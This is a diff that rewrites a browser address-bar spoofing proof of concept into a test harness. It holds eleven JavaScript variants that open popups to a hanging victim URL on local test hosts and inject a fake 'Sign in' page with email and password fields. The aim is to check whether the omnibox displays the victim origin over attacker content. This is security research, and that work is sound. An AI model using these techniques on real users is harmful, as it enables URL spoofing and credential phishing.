@@ -1,76 +1,130 @@
-<!doctype html>
-<html>
-<head>
-<meta charset="utf-8">
-<title>Origin Desync Login PoC</title>
-<meta name="viewport" content="width=device-width, initial-scale=1">
+<!doctype html><meta charset=utf-8><title>Omnibox desync harness</title>
+<meta name=viewport content="width=device-width,initial-scale=1">
 <style>
-body{margin:0;font-family:-apple-system,BlinkMacSystemFont,system-ui;background:#f5f5f7}
-button{margin:6px;font-size:14px;padding:8px 12px}
-#panel{display:none;max-width:520px;margin:40px auto;background:#fff;padding:24px;border-radius:16px;box-shadow:0 20px 60px rgba(0,0,0,.2)}
-h2{text-align:center;margin-bottom:6px}
-.sub{text-align:center;color:#666;margin-bottom:20px}
-.download-button{margin-top:20px;width:100%;padding:12px;font-size:16px;border-radius:10px;border:none;background:#007aff;color:#fff}
-pre{margin-top:12px;background:#111;color:#0f0;padding:10px;font-size:11px;max-height:220px;overflow:auto;white-space:pre-wrap}
-#diag{max-width:520px;margin:20px auto;background:#fff;padding:16px;border-radius:12px;font-size:13px}
-#diag b{font-family:ui-monospace,Menlo,monospace}
+body{font-family:system-ui;background:#f6f7f9;margin:0;padding:24px;max-width:860px}
+h1{font-size:19px}h2{font-size:14px;margin:22px 0 6px;color:#444}
+.v{background:#fff;border:1px solid #e2e4e8;border-radius:10px;padding:12px 14px;margin:8px 0}
+.v b{font-family:ui-monospace,Menlo,monospace;font-size:13px}
+.v p{margin:5px 0;font-size:13px;color:#555}
+.exp{color:#8a6d00;font-size:12px}
+button{padding:7px 13px;font-size:13px;border-radius:6px;border:1px solid #c6c9ce;background:#fff;cursor:pointer}
+pre{background:#111;color:#0f0;padding:10px;font-size:11px;border-radius:8px;white-space:pre-wrap}
+code{background:#eceef1;padding:1px 5px;border-radius:4px;font-size:12px}
 </style>
-</head>
-<body>
+<h1>Omnibox / visible-entry desync harness</h1>
+<pre id=st></pre>
+<p style="font-size:13px">Attacker origin is <code>http://127.0.0.1:8030</code>. The pending URL to look for is
+<code>http://localhost:8030/hang</code>. <b>A finding = the omnibox reads <code>localhost:8030</code> while
+attacker-controlled pixels are on screen in that same tab.</b> Blank white page with the victim URL is
+NOT a finding.</p>
 
-<div id="diag">
-  <div>THE ONLY THING THAT MATTERS — compare these to the omnibox:</div>
-  <pre id="state"></pre>
-  <div style="text-align:center">
-    <button id="trigger">1. Start PoC (pushState + hang nav)</button>
-  </div>
-</div>
+<h2>Group 1 &mdash; the documented exception (renderer-initiated pending URL in a new tab)</h2>
 
-<div id="panel">
-  <h2>Download File</h2>
-  <div class="sub">Click below to download file.php</div>
-  <button class="download-button" onclick="downloadFile()">Download File (file.php)</button>
-</div>
+<div class=v><b>V1 baseline</b> &mdash; open popup to the hanging victim URL, never touch it.
+<p class=exp>Expect: omnibox shows localhost/hang, page blank. Confirms the exception exists.</p>
+<button onclick=v1()>run V1</button></div>
+
+<div class=v><b>V2 document.write</b> &mdash; V1, then write spoof into the popup after 1.5s.
+<p class=exp>Expect: omnibox reverts to blank. This is the mitigation. If it does NOT revert, that is the bug.</p>
+<button onclick=v2()>run V2</button></div>
+
+<div class=v><b>V3 DOM mutation instead of write</b> &mdash; mutate via appendChild / body.style.
+<p class=exp>Probes whether only document.write trips DidAccessInitialMainDocument.</p>
+<button onclick=v3()>run V3</button></div>
+
+<div class=v><b>V4 w.eval &mdash; run the mutation INSIDE the popup realm</b>
+<p class=exp>Key probe. The IPC fires when another window touches the initial document. Here the script
+executes in the popup's own realm, so only the compositor-frame defense should catch it.</p>
+<button onclick=v4()>run V4</button></div>
+
+<div class=v><b>V5 minimal paint</b> &mdash; w.eval, but draw only a 1px near-white element.
+<p class=exp>Probes CompositorFrame::HasVisuallyNonEmptyContent(). If a near-empty paint is not counted
+"visually non-empty", the defense never fires &mdash; then escalate the payload.</p>
+<button onclick=v5()>run V5</button></div>
+
+<div class=v><b>V6 write first, then navigate</b> &mdash; about:blank, write spoof, then hang nav.
+<p class=exp>Expect closed: flag already set before the navigation starts.</p>
+<button onclick=v6()>run V6</button></div>
+
+<div class=v><b>V7 replaceState reset path</b> &mdash; about:blank, write, replaceState, then hang nav.
+<p class=exp>Expect closed: is_initial_navigation_ is cleared unconditionally on any commit, same-document
+included. Run it anyway &mdash; source reading can be wrong.</p>
+<button onclick=v7()>run V7</button></div>
+
+<h2>Group 2 &mdash; non-committing navigations (does the aborted URL stick?)</h2>
+
+<div class=v><b>V8 204 No Content</b> &mdash; popup to a 204, then write spoof.
+<p class=exp>204 never commits. Probes the DiscardPendingEntry / ShouldPreserveAbortedURLs path.</p>
+<button onclick=v8()>run V8</button></div>
+
+<div class=v><b>V9 Content-Disposition download</b> &mdash; popup to a slow attachment, then write spoof.
+<p class=exp>Same path, different abort reason. This is the instinct your original PoC had.</p>
+<button onclick=v9()>run V9</button></div>
+
+<div class=v><b>V10 slow redirect then 204</b> &mdash; probes the URL shown across a redirect chain that
+never commits.
+<button onclick=v10()>run V10</button></div>
+
+<h2>Group 3 &mdash; browser-initiated pending URL (not covered by the blank-tab check)</h2>
+
+<div class=v><b>V11 beforeunload stall</b> &mdash; arms a beforeunload handler on THIS tab.
+<p class=exp>After arming, type <code>http://localhost:8030/hang</code> in the omnibox and press Enter. The dialog
+stalls a browser-initiated navigation while these pixels stay on screen. Note the omnibox while the
+dialog is up, and again after you click "Stay".</p>
+<button onclick=v11()>arm beforeunload</button> <button onclick=v11off()>disarm</button></div>
 
 <script>
-const panel = document.getElementById('panel');
-const stateEl = document.getElementById('state');
-let navFired = false;
-
-function refresh() {
-  stateEl.textContent =
-    'location.href    = ' + location.href + '\n' +
-    'location.origin  = ' + location.origin + '\n' +
-    'document.domain  = ' + document.domain + '\n' +
-    'hang nav fired   = ' + navFired + '\n' +
-    'readyState       = ' + document.readyState + '\n' +
-    'time             = ' + new Date().toISOString();
+const ATT='http://127.0.0.1:8030', VIC='http://localhost:8030', HANG=VIC+'/hang';
+const SP=`<!doctype html><meta charset=utf-8><title>Sign in</title>
+<style>body{font-family:system-ui;background:#fff;margin:0;padding:48px;text-align:center}
+input{display:block;margin:10px auto;padding:10px;width:260px;font-size:15px}
+button{padding:10px 24px;font-size:15px;background:#1a73e8;color:#fff;border:none;border-radius:6px}
+.o{font-size:22px;margin-bottom:4px}.n{color:#5f6368;font-size:13px;margin-top:18px}</style>
+<div class=o>Sign in</div><div style="color:#5f6368">to continue</div>
+<input placeholder="Email"><input type=password placeholder="Password">
+<button>Next</button>
+<div class=n>ATTACKER-CONTROLLED PIXELS<br>If the omnibox reads localhost:8030, this is a spoof.</div>`;
+let log=[];
+function L(m){log.unshift(new Date().toISOString().slice(11,23)+'  '+m);render()}
+function render(){
+ document.getElementById('st').textContent=
+  'this tab location = '+location.href+'\nthis tab origin   = '+location.origin+
+  '\n\n'+log.slice(0,10).join('\n');
 }
-setInterval(refresh, 300); refresh();
+render();
+const pop=u=>window.open(u,'_blank','width=560,height=520');
 
-function downloadFile(){
-  const b = new Blob(["<?php echo 'x'; ?>"], {type:'text/plain'});
-  const u = URL.createObjectURL(b);
-  const a = document.createElement('a');
-  a.href = u; a.download = 'file.php';
-  document.body.appendChild(a); a.click(); a.remove();
-}
-
-document.getElementById('trigger').onclick = () => {
-  history.pushState({}, '', '/trusted');
-  panel.style.display = 'block';
-  // Hanging cross-origin navigation. If Chrome were vulnerable, the omnibox
-  // would switch to google.com while THIS document stays rendered.
-  setTimeout(() => { navFired = true; location.href = 'https://google.com:9090'; }, 600);
-};
-
-// Original PoC fired this on first load too, so it navigated away before any
-// interaction. Only the bfcache-restore case is interesting.
-window.addEventListener('pageshow', (e) => {
-  if (!e.persisted) return;
-  navFired = true;
-  location.href = 'https://google.com:9090';
-});
+function v1(){const w=pop(HANG);L('V1 popup -> '+HANG+' (untouched)')}
+function v2(){const w=pop(HANG);L('V2 popup opened, writing in 1.5s');
+ setTimeout(()=>{try{w.document.open();w.document.write(SP);w.document.close();L('V2 document.write done')}catch(e){L('V2 write FAILED: '+e)}},1500)}
+function v3(){const w=pop(HANG);L('V3 popup opened, DOM mutation in 1.5s');
+ setTimeout(()=>{try{const d=w.document;d.body.style.background='#fff';
+  const h=d.createElement('div');h.textContent='ATTACKER PIXELS (appendChild)';
+  h.style.cssText='font:600 20px system-ui;padding:60px;text-align:center';
+  d.body.appendChild(h);L('V3 appendChild done')}catch(e){L('V3 FAILED: '+e)}},1500)}
+function v4(){const w=pop(HANG);L('V4 popup opened, w.eval in 1.5s');
+ setTimeout(()=>{try{w.eval('document.open();document.write('+JSON.stringify(SP)+');document.close();');
+  L('V4 w.eval done (ran inside popup realm)')}catch(e){L('V4 w.eval FAILED: '+e)}},1500)}
+function v5(){const w=pop(HANG);L('V5 popup opened, minimal paint in 1.5s');
+ setTimeout(()=>{try{w.eval("var d=document.createElement('div');d.style.cssText='width:1px;height:1px;background:#fefefe';document.documentElement.appendChild(d);");
+  L('V5 minimal paint done - check omnibox, then run V4 to compare')}catch(e){L('V5 FAILED: '+e)}},1500)}
+function v6(){const w=pop('about:blank');L('V6 about:blank, write, then nav');
+ try{w.document.write(SP);w.document.close()}catch(e){L('V6 write failed: '+e)}
+ setTimeout(()=>{try{w.location=HANG;L('V6 nav issued')}catch(e){L('V6 nav FAILED: '+e)}},1200)}
+function v7(){const w=pop('about:blank');L('V7 about:blank, write, replaceState, then nav');
+ try{w.document.write(SP);w.document.close()}catch(e){L('V7 write failed: '+e)}
+ setTimeout(()=>{try{w.history.replaceState({},'',ATT+'/x');L('V7 replaceState ok -> '+w.location.href)}
+  catch(e){L('V7 replaceState REJECTED: '+e)}
+  setTimeout(()=>{try{w.location=HANG;L('V7 nav issued')}catch(e){L('V7 nav FAILED: '+e)}},600)},900)}
+function v8(){const w=pop(VIC+'/204');L('V8 popup -> /204, writing in 2s');
+ setTimeout(()=>{try{w.document.open();w.document.write(SP);w.document.close();L('V8 write done')}catch(e){L('V8 write FAILED: '+e)}},2000)}
+function v9(){const w=pop(VIC+'/dl');L('V9 popup -> /dl (slow attachment), writing in 4s');
+ setTimeout(()=>{try{w.document.open();w.document.write(SP);w.document.close();L('V9 write done')}catch(e){L('V9 write FAILED: '+e)}},4000)}
+function v10(){const w=pop(VIC+'/slowredir');L('V10 popup -> /slowredir, writing in 5s');
+ setTimeout(()=>{try{w.document.open();w.document.write(SP);w.document.close();L('V10 write done')}catch(e){L('V10 write FAILED: '+e)}},5000)}
+let bu=null;
+function v11(){bu=e=>{e.preventDefault();return e.returnValue='stall'};
+ window.addEventListener('beforeunload',bu);
+ L('V11 armed. Now TYPE '+HANG+' in the omnibox and press Enter.')}
+function v11off(){if(bu)window.removeEventListener('beforeunload',bu);bu=null;L('V11 disarmed')}
 </script>
-</body>
-</html>
